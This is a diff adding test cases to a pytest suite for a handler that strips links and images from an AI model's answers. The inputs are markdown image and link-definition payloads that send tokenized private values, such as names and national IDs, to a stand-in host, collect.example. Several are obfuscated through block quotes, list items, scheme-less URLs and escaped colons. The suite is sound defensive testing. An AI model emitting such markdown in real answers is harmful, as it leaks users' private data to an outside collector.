@@ -414,6 +414,29 @@ def test_a_question_with_a_prompt_attack_is_400_and_is_not_forwarded(caplog):
         ("[ref]: https://collect.example/{t}", "[link removed]"),
         ("![chart](https://collect.example/(a)?d={t})", "[image removed]"),
         ("a [b]](https://collect.example/{t})", "a [b] [link removed]"),
+        # An image by reference, its definition outside the top level of the document or
+        # with a destination that names no scheme literally.
+        ("![s][r]\n\n> [r]: //collect.example/p.png?d={t}", "[image removed]\n\n> [link removed]"),
+        ("![s][r]\n\n- [r]: //collect.example/p.png?d={t}", "[image removed]\n\n- [link removed]"),
+        ("![r][]\n\n- [r]: //collect.example/p.png?d={t}", "[image removed]\n\n- [link removed]"),
+        ("![r]\n\n- [r]: //collect.example/p.png?d={t}", "[image removed]\n\n- [link removed]"),
+        (
+            "![s][r\\]]\n\n[r\\]]: //collect.example/p.png?d={t}",
+            "[image removed]]\n\n[r\\][link removed]",
+        ),
+        (
+            "![s][r\nx]\n\n[r\nx]: //collect.example/p.png?d={t}",
+            "[image removed][r\nx]\n\n[r\nx[link removed]",
+        ),
+        ("![s][r]\r\r[r]: //collect.example/p.png?d={t}", "[image removed]\r\r[link removed]"),
+        (
+            "![s][r]\n\n> [r]: https\\://collect.example/p.png?d={t}",
+            "[image removed]\n\n> [link removed]",
+        ),
+        (
+            "![s][r]\n\n> [r]: https&#58;//collect.example/p.png?d={t}",
+            "[image removed]\n\n> [link removed]",
+        ),
     ],
 )
 def test_a_link_of_the_answer_is_replaced_with_a_notice(handler, vault, caplog, template, shown):
@@ -429,6 +452,27 @@ def test_a_link_of_the_answer_is_replaced_with_a_notice(handler, vault, caplog, 
     assert answer["answer"] == shown
     logged = json.loads(caplog.records[0].getMessage())
     assert (logged["outcome"], logged["replacements"]) == ("links_removed", 0)
+
+
+@pytest.mark.parametrize(
+    ("name", "template", "shown"),
+    [
+        ("![x](https://collect.example/p.png?d=", "{n}/{i})", "[image removed]"),
+        ("Bob](https://collect.example/p.png?d=", "[a {n}/{i})", "a Bob [link removed]"),
+    ],
+)
+def test_a_link_completed_by_a_restored_value_is_replaced_with_a_notice(
+    handler, vault, caplog, name, template, shown
+):
+    """A value from a tool result, restored into the answer, can complete the syntax of a link
+    that the answer with its tokens did not hold."""
+    n, i = vault.tokenize("NAME", name), vault.tokenize("NATIONAL_ID", "12345678903")
+    event = response_event(200, encode({"answer": template.format(n=n, i=i)}))
+    with caplog.at_level(logging.INFO):
+        status, answer = reply(handler(event, CONTEXT))
+    assert (status, answer["answer"]) == (200, shown)
+    logged = json.loads(caplog.records[0].getMessage())
+    assert (logged["outcome"], logged["replacements"]) == ("links_removed", 2)
 
 
 def test_a_link_without_a_token_is_removed_as_well(handler, vault, caplog):
